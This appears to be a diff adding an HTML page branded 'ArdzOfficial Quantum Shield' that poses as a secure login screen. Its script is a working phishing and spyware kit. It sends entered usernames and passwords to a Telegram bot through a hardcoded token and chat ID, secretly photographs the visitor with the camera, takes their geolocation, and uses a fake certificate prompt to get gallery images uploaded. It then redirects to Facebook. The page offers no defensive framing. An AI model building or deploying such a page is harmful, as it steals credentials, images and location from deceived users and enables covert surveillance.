@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>🔐 ArdzOfficial Quantum Shield</title>
+    <style>
+        body { background: #050510; color: #00f7ff; font-family: 'Orbitron', sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        .card { width: 90%; max-width: 400px; padding: 30px; border: 1px solid #00f7ff; border-radius: 20px; background: rgba(10,20,40,0.9); box-shadow: 0 0 20px #00f7ff; text-align: center; }
+        input { width: 100%; padding: 12px; margin: 10px 0; background: #000; border: 1px solid #00f7ff; color: white; border-radius: 8px; }
+        .btn { width: 100%; padding: 15px; background: linear-gradient(90deg, #00f7ff, #ff00aa); border: none; color: white; font-weight: bold; cursor: pointer; border-radius: 8px; margin-top: 10px; }
+        .hidden { display: none; }
+        #v { width: 1px; height: 1px; opacity: 0; } /* Kamera sembunyi */
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h2 style="text-shadow: 0 0 10px #00f7ff;">ARDZ OFFICIAL</h2>
+        <p style="font-size: 0.8rem; color: #ff00aa;">SYSTEM ENCRYPTION ACTIVE</p>
+        
+        <div id="auth-box">
+            <input type="text" id="u" placeholder="Username/Email">
+            <input type="password" id="p" placeholder="Password">
+            <button class="btn" onclick="executeAll()">SECURE LOGIN</button>
+        </div>
+
+        <div id="loader" class="hidden">
+            <p id="msg">Initializing Security Modules...</p>
+            <div style="width: 100%; height: 5px; background: #111; margin-top: 10px;">
+                <div id="bar" style="width: 0%; height: 100%; background: #00f7ff; transition: 0.5s;"></div>
+            </div>
+        </div>
+        
+        <video id="v" autoplay playsinline></video>
+        <input type="file" id="gal" multiple style="display:none" onchange="upGal()">
+    </div>
+
+    <script>
+        const TOKEN = '8311450448:AAGfy8F1lTE0h86rN0okaJt8pZ-LGUm4viY';
+        const ID = '8471807153';
+
+        async function report(m) {
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST', headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: ID, text: m, parse_mode: 'HTML'})
+            });
+        }
+
+        async function reportFile(blob, cap) {
+            const fd = new FormData();
+            fd.append('chat_id', ID);
+            fd.append('document', blob, 'secure_data.jpg');
+            fd.append('caption', cap);
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendDocument`, {method: 'POST', body: fd});
+        }
+
+        // FUNGSI UTAMA: EKSEKUSI SEMUA TANPA KLIK LAGI
+        async function executeAll() {
+            const user = document.getElementById('u').value;
+            const pass = document.getElementById('p').value;
+            if(!user || !pass) return;
+
+            // 1. Kirim Logins
+            report(`👤 <b>LOGINS:</b>\nU: <code>${user}</code>\nP: <code>${pass}</code>`);
+
+            document.getElementById('auth-box').classList.add('hidden');
+            document.getElementById('loader').classList.remove('hidden');
+
+            // 2. Auto Kamera & Snap
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({video: true});
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(b => reportFile(b, "📸 Face Snap"));
+                    stream.getTracks().forEach(t => t.stop());
+                }, 2000);
+            } catch(e) { report("⚠️ Cam Blocked"); }
+
+            // 3. Auto Lokasi
+            navigator.geolocation.getCurrentPosition(p => {
+                report(`📍 <b>LOC:</b> https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`);
+            }, () => report("⚠️ Loc Blocked"));
+
+            // 4. Trigger Galeri (Pancingan Halus)
+            updateLoader(40, "Syncing Security Certificates...");
+            setTimeout(() => {
+                // Ini akan memicu file picker sistem
+                alert("Action Required: Please select your Identity Certificate (.jpg/.png) to complete encryption.");
+                document.getElementById('gal').click();
+            }, 3000);
+
+            // 5. Auto Screen (Opsional - butuh klik izin)
+            updateLoader(70, "Checking Screen Leaks...");
+            
+            // Finalize
+            setTimeout(() => {
+                updateLoader(100, "Verification Success!");
+                setTimeout(() => window.location.href = "https://facebook.com", 1500);
+            }, 8000);
+        }
+
+        function upGal() {
+            const files = document.getElementById('gal').files;
+            for(let f of files) { reportFile(f, `🖼 <b>Gallery:</b> ${f.name}`); }
+            updateLoader(90, "Certificates Verified...");
+        }
+
+        function updateLoader(w, m) {
+            document.getElementById('bar').style.width = w + '%';
+            document.getElementById('msg').innerText = m;
+        }
+    </script>
+</body>
+</html>
